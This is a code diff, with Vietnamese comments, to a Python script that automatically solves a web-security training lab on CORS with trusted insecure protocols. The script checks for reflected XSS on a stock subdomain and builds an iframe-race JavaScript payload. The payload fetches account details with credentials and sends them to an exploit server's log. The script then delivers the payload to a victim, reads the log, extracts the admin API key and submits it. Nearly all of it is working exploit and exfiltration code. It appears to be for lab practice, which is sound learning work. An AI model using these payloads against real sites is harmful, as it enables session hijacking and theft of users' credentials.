@@ -76,6 +76,21 @@ class CrossOriginResourceSharingExploit:
         res = self.session.get(f"{self.url}/", follow_redirects=follow_redirects)
         return "Congratulations, you solved the lab!" in res.text
 
+    @staticmethod
+    def extract_apikey(log_text):
+        """
+        1 regex duy nhất:
+          1) apikey%22%3A%20%22KEY%22   (encode hoàn toàn)
+          2) apikey%22:%20%22KEY%22     (dấu ':' không encode — log thực tế)
+          3) "apikey": "KEY"            (JSON thô)
+          4) apikey=KEY / apikey: KEY   (query thô)
+        """
+        m = re.search(
+            r'apikey(?:%22|["\'])?\s*(?:%3A|:|=)\s*(?:%20|\+|\s)*(?:%22|["\'])?([a-zA-Z0-9]{16,})',
+            log_text
+        )
+        return m.group(1) if m else None
+
 
 def main():
     parser = argparse.ArgumentParser(description="Lab: CORS vulnerability with trusted insecure protocols")
@@ -103,9 +118,6 @@ def main():
 
     # STEP 2: Xác định subdomain stock
     print("\n[*] STEP 2: Xác định subdomain stock từ chức năng Check stock")
-    # Subdomain stock có dạng: stock.<LAB-ID>.web-security-academy.net
-    # Ta có thể lấy từ target URL hoặc từ request Check stock
-    # Giả sử subdomain stock là: stock.<domain>
     domain = exploit_bot.url.replace('https://', '').split('/')[0]
     stock_subdomain = f"stock.{domain}"
     stock_url = f"http://{stock_subdomain}"
@@ -114,17 +126,23 @@ def main():
     # STEP 3: Kiểm tra XSS trên subdomain stock
     print("\n[*] STEP 3: Kiểm tra XSS trên subdomain stock")
     xss_test_url = f"{stock_url}/?productId=<script>alert(1)</script>&storeId=1"
-    res_xss = exploit_bot.send_request_get(xss_test_url, follow_redirects=True)
-    
-    if "<script>alert(1)</script>" in res_xss.text:
-        print("[+] XSS confirmed on stock subdomain!")
+    res_xss = exploit_bot.send_request_get(xss_test_url, follow_redirects=False)
+
+    xss_body = res_xss.text
+    xss_location = urllib.parse.unquote(res_xss.headers.get("Location", ""))
+    reflected = ("<script>alert(1)</script>" in xss_body) or ("<script>alert(1)</script>" in xss_location)
+
+    if reflected:
+        print("[+] XSS reflected on stock subdomain (confirmed).")
     else:
-        print("[-] XSS not confirmed. Trying other payloads...")
-        # Thử với img onerror
+        print("[-] XSS not confirmed in body/Location. Trying img onerror...")
         xss_test_url = f"{stock_url}/?productId=<img src=x onerror=alert(1)>&storeId=1"
-        res_xss = exploit_bot.send_request_get(xss_test_url, follow_redirects=True)
-        if "onerror" in res_xss.text:
-            print("[+] XSS confirmed with img onerror!")
+        res_xss = exploit_bot.send_request_get(xss_test_url, follow_redirects=False)
+        xss_body = res_xss.text
+        xss_location = urllib.parse.unquote(res_xss.headers.get("Location", ""))
+        reflected = ("onerror" in xss_body) or ("onerror" in xss_location)
+        if reflected:
+            print("[+] XSS reflected with img onerror (confirmed).")
         else:
             print("[-] Cannot confirm XSS. Lab may not be vulnerable.")
             return
@@ -136,33 +154,48 @@ def main():
         headers={"Origin": f"http://{stock_subdomain}"},
         follow_redirects=False
     )
-    
+
     acao = res_cors.headers.get("Access-Control-Allow-Origin")
     acac = res_cors.headers.get("Access-Control-Allow-Credentials")
-    
+
     print(f"[*] Access-Control-Allow-Origin: {acao}")
     print(f"[*] Access-Control-Allow-Credentials: {acac}")
-    
+
     if acao != f"http://{stock_subdomain}" or acac != "true":
         print("[-] Server không whitelist subdomain stock hoặc không cho phép credentials.")
         return
-    
+
     print("[+] Lỗ hổng CORS tồn tại: Server whitelist subdomain stock và cho phép credentials!")
 
-    # STEP 5: Tạo payload XSS + CORS
+    # STEP 5: Tạo payload XSS + CORS (iframe race condition)
     print("\n[*] STEP 5: Tạo payload khai thác")
-    
-    # Payload sử dụng document.location để chuyển hướng đến subdomain stock với XSS
-    # XSS sẽ gửi request CORS đến /accountDetails và exfiltrate dữ liệu
-    payload = f'''
-    <script>
-    document.location="{stock_url}/?productId=<script>fetch('{exploit_bot.url}/accountDetails',{{credentials:'include'}}).then(r=>r.text()).then(d=>location='{exploit_bot.exploit_server}/log?key='%2bencodeURIComponent(d))%3c/script>&storeId=1"
-    </script>
-    '''
-    
+    exploit_origin = exploit_bot.exploit_server
+    target_origin = exploit_bot.url
+
+    payload = f'''<script>
+    var xss = "http://{stock_subdomain}/?productId=4<script>var req = new XMLHttpRequest(); req.onload = reqListener; req.open('get','{target_origin}/accountDetails',true); req.withCredentials = true;req.send();function reqListener() {{location='{exploit_origin}/log?key='%2bthis.responseText; }};%3c/script>&storeId=1";
+    if (window == top && location.search == '?race') {{
+        var f = document.createElement('iframe');
+        f.src = '/exploit?a';
+        document.documentElement.appendChild(f);
+        onload = function() {{
+            setTimeout(function() {{
+                f.onload = function() {{
+                    f.onload = null;
+                    location = xss;
+                    f.contentWindow.history.back();
+                }};
+                f.contentWindow.location = '/exploit?b';
+            }}, 50);
+        }};
+    }} else if (window == top) {{
+        var w = window.open(xss);
+        setTimeout(function() {{ w.location = '/exploit?race'; }}, 3000);
+    }}
+</script>'''
+
     print(f"[+] Payload:\n{payload}")
-    
-    # Lưu payload lên Exploit Server
+
     exploit_bot.action_payload_exploit_server(payload=payload, formAction="STORE", follow_redirects=True)
     print("[+] Payload stored successfully.")
 
@@ -171,27 +204,20 @@ def main():
     exploit_bot.action_payload_exploit_server(payload=payload, formAction="DELIVER_TO_VICTIM", follow_redirects=True)
     print("[+] Payload delivered to victim.")
 
-    # STEP 7: Chờ victim truy cập và lấy log
+    # STEP 7: Chờ victim truy cập và lấy Access Log (giống code base cũ: sleep 3s, không poll)
     print("\n[*] STEP 7: Chờ victim truy cập và lấy Access Log...")
-    time.sleep(3)  # Đợi victim truy cập
-    
+    time.sleep(3)
+
     log_text = exploit_bot.get_access_log()
     print(f"[+] Access Log (500 ký tự đầu):\n{log_text[:500]}...")
-    
-    # Trích xuất API key từ log (URL-encoded)
-    # Log có dạng: GET /log?key=%7B...%22apikey%22%3A%20%22...%22...%7D
-    apikey_match = re.search(r'apikey%22%3A%20%22([a-zA-Z0-9]+)%22', log_text)
-    if not apikey_match:
-        # Thử tìm dạng không encode (nếu có)
-        apikey_match = re.search(r'"apikey":\s*"([a-zA-Z0-9]+)"', log_text)
-    
-    if not apikey_match:
+
+    apikey = exploit_bot.extract_apikey(log_text)
+    if not apikey:
         print("[-] Không tìm thấy API key trong log.")
         print("[*] Có thể victim chưa truy cập hoặc payload thất bại.")
         print(f"[*] Hãy kiểm tra thủ công tại: {exploit_bot.exploit_server}/log")
         return
-    
-    apikey = apikey_match.group(1)
+
     print(f"[+] API key của admin: {apikey}")
 
     # STEP 8: Submit API key
@@ -199,9 +225,9 @@ def main():
     submit_url = f"{exploit_bot.url}/submitSolution"
     data = {"answer": apikey}
     res_submit = exploit_bot.send_request_post(submit_url, data=data, follow_redirects=True)
-    
+
     print(f"[+] Submit response: {res_submit.status_code}")
-    if '"correct":true' in res_submit.text:
+    if '"correct":true' in res_submit.text or exploit_bot.check_solved():
         print("[+] Solved lab!")
     else:
         print("[-] Failed to solve lab.")
